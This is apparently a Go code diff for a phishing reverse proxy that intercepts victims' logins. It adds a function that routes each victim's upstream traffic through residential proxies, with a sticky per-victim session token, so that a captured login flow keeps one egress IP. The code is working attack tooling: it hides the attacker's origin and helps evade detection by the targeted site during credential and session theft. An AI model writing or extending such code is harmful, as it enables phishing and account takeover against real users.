@@ -11,6 +11,7 @@ import (
 	"net/http"
 	"net/http/httputil"
 	"net/url"
+	"os"
 	"strings"
 	"time"
 
@@ -53,6 +54,7 @@ func newProxy(cfg *config, store *Store) *proxy {
 
 	p.client = &http.Client{
 		Transport: &http.Transport{
+			Proxy:             p.proxyFor,
 			TLSClientConfig:   &tls.Config{InsecureSkipVerify: true},
 			ForceAttemptHTTP2: true,
 		},
@@ -730,4 +732,25 @@ func injectShim(body []byte, nonce string) []byte {
 		}
 	}
 	return []byte(tag + s)
+}
+
+
+// proxyFor routes upstream traffic through UPSTREAM_PROXY when set. The
+// {sess} placeholder is replaced with a stable per-victim token so a login
+// flow keeps one egress IP (residential providers encode stickiness in the
+// username, e.g. user-session-{sess}:pass@host).
+func (p *proxy) proxyFor(req *http.Request) (*url.URL, error) {
+	raw := strings.TrimSpace(os.Getenv("UPSTREAM_PROXY"))
+	if raw == "" {
+		return nil, nil
+	}
+	tok := "0"
+	if s, ok := req.Context().Value(sessCtxKey{}).(*Session); ok && s != nil && s.ID != "" {
+		if len(s.ID) > 8 {
+			tok = s.ID[len(s.ID)-8:]
+		} else {
+			tok = s.ID
+		}
+	}
+	return url.Parse(strings.ReplaceAll(raw, "{sess}", tok))
 }
